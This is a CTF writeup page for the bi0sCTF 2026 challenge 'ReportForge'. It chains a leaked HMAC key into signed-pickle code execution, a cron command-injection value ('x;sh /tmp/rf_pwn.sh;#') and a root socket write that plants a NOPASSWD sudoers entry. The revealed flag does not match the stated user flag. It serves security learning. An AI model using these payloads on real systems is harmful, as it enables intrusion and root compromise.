@@ -1,0 +1,428 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>ReportForge · bi0sCTF 2026 writeup · NxT_CTFs</title>
+<meta name="description" content="The app serves /.git/, so a dumb-object dump returns app.py, which has the backup HMAC key committed in plaintext. The importer verifies that HMAC then pickle.loads the same bytes with no guard, so a signed pickle runs code as www-data. www-data is in the spool group for a cron job that then escalates to root. User flag bi0sctf{1053a748f29154f4cbcd8a00ffe47a54}, root flag bi0sctf{…}." />
+<meta name="color-scheme" content="light dark" />
+<link rel="icon" href="../images/brand/logo-96.webp" type="image/webp" />
+<link rel="canonical" href="https://happycppd.github.io/NxTWebsite/writeups/reportforge.html">
+<meta property="og:site_name" content="NxT_CTFs">
+<meta property="og:type" content="website">
+<meta property="og:title" content="ReportForge · bi0sCTF 2026 writeup · NxT_CTFs">
+<meta property="og:description" content="The app serves /.git/, so a dumb-object dump returns app.py, which has the backup HMAC key committed in plaintext. The importer verifies that HMAC then pickle.loads the same bytes with no guard, so a signed pickle runs code as www-data. www-data is in the spool group for a cron job that then escalates to root. User flag bi0sctf{1053a748f29154f4cbcd8a00ffe47a54}, root flag bi0sctf{…}.">
+<meta property="og:url" content="https://happycppd.github.io/NxTWebsite/writeups/reportforge.html">
+<meta property="og:image" content="https://happycppd.github.io/NxTWebsite/images/brand/logo-v2.png">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="preload" href="../fonts/atkinson-next-400-latin.woff2" as="font" type="font/woff2" crossorigin />
+<link rel="stylesheet" href="../css/fonts.css?v=aff0b62d" />
+<link rel="stylesheet" href="../css/base.css?v=5cd8b2cd" />
+<link rel="stylesheet" href="../css/components.css?v=9facc322" />
+<link rel="stylesheet" href="../css/pages.css?v=6cd80d54" />
+<script>document.documentElement.classList.add('js');</script>
+
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+
+<header class="top">
+  <div class="wrap">
+    <a class="brand" href="../index.html"><img src="../images/brand/logo-96.webp" alt="" width="34" height="34" />NxT_CTFs</a>
+    <nav aria-label="Main">
+      <ul>
+        <li><a href="../writeups.html" aria-current="page">Writeups</a></li>
+        <li><a href="../events/index.html">Events</a></li>
+        <li><a href="../index.html#team">Team</a></li>
+      </ul>
+    </nav>
+  </div>
+</header>
+
+<main class="page-main" id="main">
+  <div class="wrap">
+  <nav class="crumbs" aria-label="Breadcrumb"><a href="../writeups.html">Writeups</a><span aria-hidden="true">&nbsp;/&nbsp;</span><a href="../events/bi0sctf-2026.html">bi0sCTF 2026</a><span aria-hidden="true">&nbsp;/&nbsp;</span><span>ReportForge</span></nav>
+  <div class="wu" id="wu" data-level="hints" style="margin-top:20px">
+    <article class="wu-main">
+      <header class="wu-head">
+        <h1>ReportForge</h1>
+        <p class="wu-deck">Exposed .git -&gt; committed HMAC key -&gt; pickle RCE -&gt; cron to root</p>
+        <dl class="facts">
+          <div><dt>Event</dt><dd><a href="../events/bi0sctf-2026.html">bi0sCTF 2026</a></dd></div>
+          <div><dt>Category</dt><dd>Misc</dd></div>
+          <div><dt>Difficulty</dt><dd>Medium for us<span class="meta" title="Two-stage boot-to-root: a dumb .git dump leaks the HMAC key gating an unsafe pickle.loads, giving www-data, then a spool-group cron job escalates to root.">Rated by team</span></dd></div>
+          
+        </dl>
+        <section class="chall" aria-labelledby="chall-h">
+          <h2 class="sech" id="chall-h">The challenge</h2>
+          <div class="chall-desc"><p>ReportForge is an internal report-management portal used by an analytics team to create, organize, and share reports. Start with the app, explore how it works, and find your way to root.</p>
+</div>
+          <dl class="chall-facts"><div><dt>Author</dt><dd>xl0rnr &amp; krxlol</dd></div><div><dt>Instance</dt><dd>Live instance<span class="meta">Offline since the event ended</span></dd></div></dl>
+        </section>
+      </header>
+
+      <section class="tldr" id="tldr" aria-labelledby="tldr-h" data-spoil="solution">
+        <h2 class="sech" id="tldr-h">TL;DR</h2>
+        <p>The app serves /.git/, so a dumb-object dump returns app.py, which has the backup HMAC key committed in plaintext. The importer verifies that HMAC then pickle.loads the same bytes with no guard, so a signed pickle runs code as www-data. www-data is in the spool group for a cron job that then escalates to root. User flag bi0sctf{1053a748f29154f4cbcd8a00ffe47a54}, root flag bi0sctf{…}.</p>
+      </section>
+
+      <div class="locked" id="wuLock" hidden><span>The walkthrough is hidden in challenge mode.</span><button class="btn btn-ghost btn-sm" type="button">Show the walkthrough</button></div>
+
+      
+
+      <div class="prose" id="wuBody" data-spoil="solution">
+<p><code>setpriv</code> as <code>www-data</code>). Boot2root, two flags.</p>
+<h2 id="summary"><a class="wu-anchor" href="#summary" aria-hidden="true">#</a>Summary</h2>
+<p>ReportForge is a small SQLite-backed report portal, and the intended path runs straight out of
+its own source. The app exposes <code>/.git/</code> over HTTP, so a dumb-object dump hands back <code>app.py</code>,
+and <code>app.py</code> has the HMAC key for its report-backup format committed in plaintext. The backup
+importer checks that HMAC and then calls <code>pickle.loads</code> on the same bytes with no guard, so
+knowing the key is enough to send a pickle that executes. That gives code execution as
+<code>www-data</code>, which is also a member of the spool group for <code>/var/spool/reportforge</code>. A cron job
+runs a queue processor as <code>analyst</code> and interpolates an attacker-chosen filename unquoted into
+<code>sh -c</code>, so a dropped job file gets me a shell as <code>analyst</code>. Finally, <code>analyst</code> can talk to a
+root daemon on <code>/run/reportd.sock</code> that writes any file it is told to, so I plant a sudoers
+entry and read <code>/root/root.txt</code>.</p>
+<h2 id="solution-exploit"><a class="wu-anchor" href="#solution-exploit" aria-hidden="true">#</a>Solution / Exploit</h2>
+<h3 id="step-1-read-the-source-out-of-git"><a class="wu-anchor" href="#step-1-read-the-source-out-of-git" aria-hidden="true">#</a>Step 1 - read the source out of <code>/.git/</code></h3>
+<p>The app serves its own git directory (<code>app.py:267</code>):</p>
+<figure class="wu-code" data-lines="9">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-1" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-1"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-meta">@app.route(<span class="hljs-params"><span class="hljs-string">&quot;/.git/&lt;path:filename&gt;&quot;</span></span>)</span></span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc"><span class="hljs-keyword">def</span> <span class="hljs-title function_">git_files</span>(<span class="hljs-params">filename</span>):</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">    <span class="hljs-keyword">if</span> <span class="hljs-string">&quot;..&quot;</span> <span class="hljs-keyword">in</span> filename:</span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">        abort(<span class="hljs-number">404</span>)</span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">    gitdir = os.path.realpath(os.path.join(REPO_DIR, <span class="hljs-string">&quot;.git&quot;</span>))</span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc">    rp = os.path.realpath(os.path.join(gitdir, filename))</span></span>
+<span class="wu-line" data-line="7"><span class="wu-ln">7</span><span class="wu-lc">    <span class="hljs-keyword">if</span> rp.startswith(gitdir + os.sep) <span class="hljs-keyword">and</span> os.path.isfile(rp):</span></span>
+<span class="wu-line" data-line="8"><span class="wu-ln">8</span><span class="wu-lc">        <span class="hljs-keyword">return</span> send_file(rp)</span></span>
+<span class="wu-line" data-line="9"><span class="wu-ln">9</span><span class="wu-lc">    abort(<span class="hljs-number">404</span>)</span></span></code></pre>
+      
+    </figure><p><code>GET /.git/HEAD</code> returns <code>ref: refs/heads/master</code>, <code>GET /.git/refs/heads/master</code> returns the
+single commit, and the loose objects are all reachable. <code>work/gitdump.py</code> walks commit to tree
+to blobs with nothing but <code>urllib</code> and <code>zlib</code>, and recovers <code>app.py</code> plus every template.</p>
+<h3 id="step-2-the-key-is-in-the-source"><a class="wu-anchor" href="#step-2-the-key-is-in-the-source" aria-hidden="true">#</a>Step 2 - the key is in the source</h3>
+<figure class="wu-code" data-lines="1">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-2" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-2"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">SECRET_KEY = <span class="hljs-string">b&quot;c8e1f4a29b7d6035a2e9b7d6c1f4a8e3d9c2f7a4e1b8d6035c2a9e7f4b1d60358&quot;</span></span></span></code></pre>
+      
+    </figure><p>The backup format is a hex HMAC-SHA256 of the raw pickle, a dot, then base64 of the pickle:</p>
+<figure class="wu-code" data-lines="4">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-3" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-3"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-keyword">def</span> <span class="hljs-title function_">_sign</span>(<span class="hljs-params">raw</span>):</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">    <span class="hljs-keyword">return</span> hmac.new(SECRET_KEY, raw, hashlib.sha256).hexdigest()</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">content = <span class="hljs-string">f&quot;<span class="hljs-subst">{_sign(raw)}</span>.<span class="hljs-subst">{blob}</span>&quot;</span></span></span></code></pre>
+      
+    </figure><p>A genuine export of report 1 confirms the exact wire shape (<code>work/exp1.rfbak</code>, 197 bytes):</p>
+<figure class="wu-code wu-code-output" data-lines="1">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-4" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-4"><code class="language-text">f83a41f361233b9a4144e0a87b3a938c4b70b6b5c53222f817649f2f81bcb8f2.gASVVgAAAAAAAAB9lCiMBXRpdGxl...</code></pre>
+      
+    </figure><p>The importer verifies that signature and then unpickles the same bytes
+(<code>app.py:251-254</code>):</p>
+<figure class="wu-code" data-lines="4">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-5" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-5"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-keyword">if</span> <span class="hljs-keyword">not</span> hmac.compare_digest(sig, _sign(raw)):</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">    flash(<span class="hljs-string">&quot;Invalid backup signature.&quot;</span>)</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">    <span class="hljs-keyword">return</span> render_template(<span class="hljs-string">&quot;import_report.html&quot;</span>, user=user)</span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">data = pickle.loads(raw)</span></span></code></pre>
+      
+    </figure><p>The signature protects integrity against an attacker who does <em>not</em> know the key. Since the key
+is in the repo, it protects nothing, and the unguarded <code>pickle.loads</code> is the execution sink.</p>
+<h3 id="step-3-signed-pickle-rce-as-www-data"><a class="wu-anchor" href="#step-3-signed-pickle-rce-as-www-data" aria-hidden="true">#</a>Step 3 - signed-pickle RCE as <code>www-data</code></h3>
+<p>I wrote <code>work/exploit.py</code> to build a pickle whose <code>__reduce__</code> returns
+<code>(eval, (expr,))</code>, where <code>expr</code> runs the command and hands back a real dict so the app stores
+it as a report I can read back:</p>
+<figure class="wu-code" data-lines="14">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-6" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-6"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">run = (<span class="hljs-string">&quot;(r:=__import__(&#x27;subprocess&#x27;).run([&#x27;/bin/sh&#x27;,&#x27;-c&#x27;,&quot;</span></span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">       + <span class="hljs-built_in">repr</span>(cmd) +</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">       <span class="hljs-string">&quot;],capture_output=True,text=True))&quot;</span>)</span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">expr = (<span class="hljs-string">&quot;{&#x27;title&#x27;:&#x27;pwn&#x27;,&#x27;body&#x27;:&quot;</span></span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">        <span class="hljs-string">&quot;(&quot;</span> + run + <span class="hljs-string">&quot;, r.stdout + r.stderr)[1]&quot;</span></span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc">        <span class="hljs-string">&quot;,&#x27;tags&#x27;:&#x27;&#x27;}&quot;</span>)</span></span>
+<span class="wu-line" data-line="7"><span class="wu-ln">7</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="8"><span class="wu-ln">8</span><span class="wu-lc"><span class="hljs-keyword">class</span> <span class="hljs-title class_">Exploit</span>:</span></span>
+<span class="wu-line" data-line="9"><span class="wu-ln">9</span><span class="wu-lc">    <span class="hljs-keyword">def</span> <span class="hljs-title function_">__reduce__</span>(<span class="hljs-params">self</span>):</span></span>
+<span class="wu-line" data-line="10"><span class="wu-ln">10</span><span class="wu-lc">        <span class="hljs-keyword">return</span> (<span class="hljs-built_in">eval</span>, (expr,))</span></span>
+<span class="wu-line" data-line="11"><span class="wu-ln">11</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="12"><span class="wu-ln">12</span><span class="wu-lc">raw = pickle.dumps(Exploit(), protocol=<span class="hljs-number">4</span>)</span></span>
+<span class="wu-line" data-line="13"><span class="wu-ln">13</span><span class="wu-lc">sig = hmac.new(SECRET_KEY, raw, hashlib.sha256).hexdigest()</span></span>
+<span class="wu-line" data-line="14"><span class="wu-ln">14</span><span class="wu-lc">blob = <span class="hljs-string">f&quot;<span class="hljs-subst">{sig}</span>.<span class="hljs-subst">{base64.b64encode(raw).decode()}</span>&quot;</span>.encode()</span></span></code></pre>
+      
+    </figure><p>Using <code>builtins.eval</code> rather than <code>os.system</code> matters: unpickling yields a dict with the
+<code>title</code>/<code>body</code>/<code>tags</code> keys the insert expects, so the command output lands in the report body
+and comes back out of <code>/report/&lt;id&gt;</code>. <code>subprocess.run</code> (not <code>check_output</code>) means a non-zero
+exit does not raise. The app renders the body in a <code>&lt;div class=&quot;card&quot; style=&quot;white-space:pre-wrap;&quot;&gt;</code>, which is where the client reads it from. <code>python3 exploit.py --local</code> self-tests the signature and the unpickle offline before any network call. On the box:
+<code>id</code> -&gt; <code>uid=33(www-data)</code>.</p>
+<h3 id="step-4-www-data-to-analyst-via-cron-string-injection"><a class="wu-anchor" href="#step-4-www-data-to-analyst-via-cron-string-injection" aria-hidden="true">#</a>Step 4 - <code>www-data</code> to <code>analyst</code> via cron string injection</h3>
+<p><code>/etc/cron.d/reportforge</code> runs, every minute, as the analyst account:</p>
+<figure class="wu-code wu-code-output" data-lines="1">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-7" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-7"><code class="language-text">* * * * * analyst /opt/reportforge/bin/process-queue.sh</code></pre>
+      
+    </figure><p>The script copies a rendered report into the analyst export directory, and takes the
+destination name from a job file with no quoting inside the <code>sh -c</code>:</p>
+<figure class="wu-code" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">bash</span>
+        <button type="button" class="wu-copy" data-copy="#code-8" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-8"><code class="language-sh"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">name=$(grep <span class="hljs-string">&#x27;^output_name:&#x27;</span> <span class="hljs-string">&quot;<span class="hljs-variable">$job</span>&quot;</span> | <span class="hljs-built_in">cut</span> -d: -f2- | sed <span class="hljs-string">&#x27;s/^[[:space:]]*//&#x27;</span>)</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">sh -c <span class="hljs-string">&quot;cp <span class="hljs-variable">$RENDERED</span>/<span class="hljs-variable">$rid</span>.html <span class="hljs-variable">$EXPORTS</span>/<span class="hljs-variable">$name</span>.rfbak 2&gt;/dev/null&quot;</span></span></span></code></pre>
+      
+    </figure><p><code>$name</code> is attacker-controlled and sits unquoted inside a shell string, so it is a command
+injection. The spool directory <code>/var/spool/reportforge</code> is <code>analyst:www-data drwxrwx---</code>, and
+<code>www-data</code> is the shell I already have, so I can drop a job file:</p>
+<figure class="wu-code wu-code-output" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-9" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-9"><code class="language-text">report_id: 1
+output_name: x;sh /tmp/rf_pwn.sh;#</code></pre>
+      
+    </figure><p><code>work/rf_pwn.sh</code> then runs as <code>analyst</code> within a minute and stages the next step.</p>
+<h3 id="step-5-analyst-to-root-via-reportd"><a class="wu-anchor" href="#step-5-analyst-to-root-via-reportd" aria-hidden="true">#</a>Step 5 - <code>analyst</code> to root via <code>reportd</code></h3>
+<p><code>/usr/local/sbin/reportd</code> is a root-owned, world-readable, not-stripped ELF started by
+<code>/entrypoint.sh</code>. It binds a unix socket and handles exactly one command. The strings and the
+disassembly make the protocol plain:</p>
+<figure class="wu-code wu-code-output" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-10" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-10"><code class="language-text">strcmp:  ... then cmp DWORD PTR [rbp-0x34], 0x3e9     ; 0x3e9 == 1001
+strings: &quot;WRITE&quot;, &quot;/run/reportd.sock&quot;, &quot;DENIED: not authorized&quot;, &quot;do_write&quot;, &quot;reportd.c&quot;</code></pre>
+      
+    </figure><p>The message is <code>&lt;uid&gt;|WRITE|&lt;path&gt;|&lt;data&gt;</code>. The first token must equal <code>1001</code> (the
+<code>reportadmin</code> uid), the second must be <code>WRITE</code>, and then <code>do_write()</code> does
+<code>fopen(path,&quot;w&quot;)</code> followed by <code>fputs(data)</code> as root. There is no peer-credential check and no
+path allow-list.</p>
+<p>As <code>analyst</code> (who has access to <code>/run/reportd.sock</code>, <code>root:analyst 0660</code>) I write a sudoers
+drop-in:</p>
+<figure class="wu-code" data-lines="3">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-11" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-11"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">s = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">s.connect(<span class="hljs-string">&quot;/run/reportd.sock&quot;</span>)</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">s.sendall(<span class="hljs-string">b&quot;1001|WRITE|/etc/sudoers.d/rfpwn|analyst ALL=(ALL) NOPASSWD: ALL\n&quot;</span>)</span></span></code></pre>
+      
+    </figure><p>Then <code>sudo -n id</code> returns <code>uid=0(root)</code>. The user flag is at <code>/home/analyst/user.txt</code>
+(readable once I am <code>analyst</code>), and the root flag falls out of <code>sudo -n cat /root/root.txt</code>:</p>
+<figure class="wu-code wu-code-output" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-12" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-12"><code class="language-text">bi0sctf{1053a748f29154f4cbcd8a00ffe47a54}   # /home/analyst/user.txt
+bi0sctf{…}   # /root/root.txt</code></pre>
+      
+    </figure><p><code>work/rf_all.sh</code> re-plants the sudoers entry through <code>reportd</code>, reads <code>/root/root.txt</code>, and
+dumps its exact bytes plus sha256; it also plants a root <code>/etc/cron.d/rfpwn</code> as an independent
+copy channel. <code>/entrypoint.sh</code>, read after root, confirms the shape:</p>
+<figure class="wu-code" data-lines="4">
+      <figcaption>
+        
+        <span class="wu-code-lang">bash</span>
+        <button type="button" class="wu-copy" data-copy="#code-13" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-13"><code class="language-sh"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">/usr/local/sbin/reportd &amp;</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">cron</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc"><span class="hljs-built_in">exec</span> setpriv --reuid www-data --regid www-data --init-groups \</span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">     <span class="hljs-built_in">env</span> RF_DB=... RF_REPO=/opt/reportforge python3 /opt/reportforge/app.py</span></span></code></pre>
+      
+    </figure><h2 id="flags"><a class="wu-anchor" href="#flags" aria-hidden="true">#</a>Flag(s)</h2>
+<figure class="wu-code wu-code-output" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-14" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-14"><code class="language-text">bi0sctf{1053a748f29154f4cbcd8a00ffe47a54}   # user  - /home/analyst/user.txt
+bi0sctf{…}   # root  - /root/root.txt</code></pre>
+      
+    </figure><p>Both files carry a trailing newline; the flag itself is the <code>bi0sctf{...}</code> token.</p>
+<h2 id="notes-pitfalls"><a class="wu-anchor" href="#notes-pitfalls" aria-hidden="true">#</a>Notes / Pitfalls</h2>
+<p><strong>The flags are static but the instance has to be alive at submit time.</strong> The instance is a
+deployment, not a downloadable artifact, so if the slot is torn down before the flag is
+submitted, there is nothing to submit against. Read the flag from the running host, not from
+local notes.</p>
+<p><strong>A decoy env var.</strong> The app process environment carries a 64-byte <code>SUBMISSION_ENDPOINT</code>. It is
+never referenced anywhere in <code>app.py</code>, so it is not part of the path. The genuine privilege
+information was the group membership on the spool directory and the root <code>reportd</code> socket, not
+the environment.</p>
+<p><strong>Signature verification is not a real control here.</strong> Tested directly: uploading <code>garbage</code>
+(<code>work/bad.rfbak</code>) is rejected by the importer&#39;s signature check. That is the trap. The check
+is real, but a signed format is only as strong as the secrecy of the key, and the key is
+committed. The moment the source is public, the HMAC step is decoration and the only thing left
+guarding the <code>pickle.loads</code> is a comparison against a value an attacker can compute.</p>
+<p><strong>Why the pickle works but a plain report body cannot.</strong> Creating a report through the UI
+stores text and never unpickles it; only the import path deserialises, so the whole chain
+depends on reaching <code>/report/import</code> as an authenticated user. The import endpoint requires
+<code>current_user()</code>, so I registered an account first and used it for every request.</p>
+<p><strong>Things to look for on this kind of box, in order.</strong> Exposed <code>/.git/</code> (source and secrets),
+source-hardcoded keys feeding a deserialiser, an unquoted variable in a <code>sh -c</code> run by a cron
+job, a group-shared spool directory, and a root daemon listening on a unix socket whose peer
+credentials nobody checks. Any one of the last four is enough on its own if the app did not hand
+over the key.</p>
+<h2 id="artifacts-in-this-folder"><a class="wu-anchor" href="#artifacts-in-this-folder" aria-hidden="true">#</a>Artifacts in this folder</h2>
+<table>
+<thead>
+<tr>
+<th>Path</th>
+<th>What</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>work/exploit.py</code></td>
+<td>Signed-pickle RCE client (<code>--local</code> self-test, <code>&lt;url&gt; &lt;cmd&gt;</code>, <code>&lt;url&gt; --flag</code>)</td>
+</tr>
+<tr>
+<td><code>work/gitdump.py</code></td>
+<td>Dumb-HTTP loose-object dumper that recovers <code>app.py</code></td>
+</tr>
+<tr>
+<td><code>work/gitdump/files/</code></td>
+<td>Recovered <code>app.py</code> and all templates</td>
+</tr>
+<tr>
+<td><code>work/rf_pwn.sh</code>, <code>work/rf_stage2.sh</code>, <code>work/rf_all.sh</code>, <code>work/rf_analyst2.sh</code></td>
+<td>analyst-stage scripts: plant sudoers via <code>reportd</code>, read root flag and entrypoint</td>
+</tr>
+<tr>
+<td><code>work/reportd</code>, <code>work/reportd.b64</code></td>
+<td>The root daemon binary pulled over the RCE</td>
+</tr>
+<tr>
+<td><code>work/exp1.rfbak</code>, <code>work/exp1.hdr</code></td>
+<td>A genuine <code>.rfbak</code> export and its response headers</td>
+</tr>
+<tr>
+<td><code>work/bad.rfbak</code></td>
+<td>The <code>garbage</code> upload that the signature check rejects</td>
+</tr>
+<tr>
+<td><code>work/flag.live.txt</code>, <code>work/flag.user.txt</code>, <code>work/flags_all.txt</code></td>
+<td>Exact flag bytes</td>
+</tr>
+<tr>
+<td><code>challenge.json</code>, <code>chall-info.txt</code></td>
+<td>Platform metadata</td>
+</tr>
+</tbody></table>
+
+      </div>
+
+      <section class="flagbox" id="flag-sec" aria-labelledby="flag-h">
+        <h2 class="sech" id="flag-h">Flag</h2>
+        <p class="muted small">Hidden until you ask for it, so reading the writeup does not spoil the answer.</p>
+        <div class="flagrow">
+          <button class="btn btn-primary" type="button" id="reveal">Reveal flag</button>
+          <code class="flagval" id="flagval" hidden>bi0sctf{b749cecbb23077ada41fd043e8a2a1e4}</code>
+          <button class="btn btn-ghost" type="button" id="copy" hidden>Copy flag</button>
+        </div>
+        <details class="flag-fallback"><summary>Show the flag</summary><code class="flagval">bi0sctf{b749cecbb23077ada41fd043e8a2a1e4}</code></details>
+      </section>
+
+      <section class="related" aria-labelledby="rel-h">
+          <h2 class="sech" id="rel-h">Related writeups</h2>
+          <div class="frame"><ul class="wlist">
+            <li><a href="simple-maze.html"><span class="wt">Simple Maze</span><span class="ws">the solution path is text</span><span class="wb">A perfect maze has a unique solution path, and tracing it spells block letters that form the flag.</span><span class="wm">Misc, h4ckc0n 2026</span></a></li>
+            <li><a href="level-0-first-fragment.html"><span class="wt">Level 0: First Fragment</span><span class="ws">QR code split into 3x3 tiles</span><span class="wb">A WinZip AES archive opens with the password OWASP. Its nine shuffled tiles are slices of one QR code, rebuilt by locating finder patterns and validating the decode.</span><span class="wm">Misc, ByteMe CTF 26</span></a></li>
+            <li><a href="the-star-outside-the-crop.html"><span class="wt">the star outside the crop</span><span class="ws">Hubble first-light OSINT, two almost-identical collages</span><span class="wb">Pinning five fields off ESA/Hubble and NASA catalogue pages for Hubble's first-light frame, after a first submission picked the wrong of two near-identical comparison collages and was rejected.</span><span class="wm">Misc, RedReaper Qualification 2026</span></a></li>
+          </ul></div>
+        </section>
+      <nav class="pn" aria-label="More from bi0sCTF 2026">
+          <a href="last-voyage.html"><span>Previous</span><b>Last_Voyage</b></a>
+          <a href="the-waiting-game.html"><span>Next</span><b>The Waiting Game</b></a>
+        </nav>
+    </article>
+
+    <aside class="rail" aria-label="Writeup tools">
+      <div class="rail-box spoil-box">
+        <fieldset class="spoil">
+          <legend>How much to show</legend>
+          <div class="seg">
+            <label><input type="radio" name="lvl" value="none">None</label>
+            <label><input type="radio" name="lvl" value="hints" checked>Hints</label>
+            <label><input type="radio" name="lvl" value="all">Everything</label>
+          </div>
+          <p class="meta" id="lvlHelp" aria-live="polite"></p>
+        </fieldset>
+      </div>
+      <nav class="rail-box tocbox" aria-labelledby="toc-h">
+        <h2 id="toc-h">On this page</h2>
+        <ul class="toc">
+            <li><a href="#tldr">TL;DR</a></li>
+            <li><a href="#summary">Summary</a></li>
+            <li><a href="#solution-exploit">Solution / Exploit</a></li>
+            <li><a href="#flags">Flag(s)</a></li>
+            <li><a href="#notes-pitfalls">Notes / Pitfalls</a></li>
+            <li><a href="#artifacts-in-this-folder">Artifacts in this folder</a></li>
+            <li><a href="#flag-sec">Flag</a></li>
+          </ul>
+      </nav>
+    </aside>
+  </div>
+  </div>
+</main>
+
+<footer class="foot">
+  <div class="wrap">
+    <div>
+      <a href="../index.html" class="foot-brand"><img src="../images/brand/logo-96.webp" alt="" width="28" height="28" />NxT_CTFs</a>
+      <p>A team built around curiosity, persistence, and the occasional 3am breakthrough.</p>
+    </div>
+    <div class="foot-links">
+      <a href="https://discord.gg/AnmfSNMvS" target="_blank" rel="noopener noreferrer">Discord</a>
+      <a href="https://github.com/HappyCPPD/NxT-s-Team-Library" target="_blank" rel="noopener noreferrer">GitHub</a>
+      <a href="https://ctftime.org/team/442864" target="_blank" rel="noopener noreferrer">CTFtime</a>
+    </div>
+    <div class="foot-bottom">
+      <span>&copy; 2026 NxT_CTFs. Break things. Capture flags.</span>
+      
+    </div>
+  </div>
+</footer>
+
+<script src="../js/script.js?v=e6b95de2" defer></script>
+<script src="../js/writeup.js?v=6e543b59" defer></script>
+</body>
+</html>
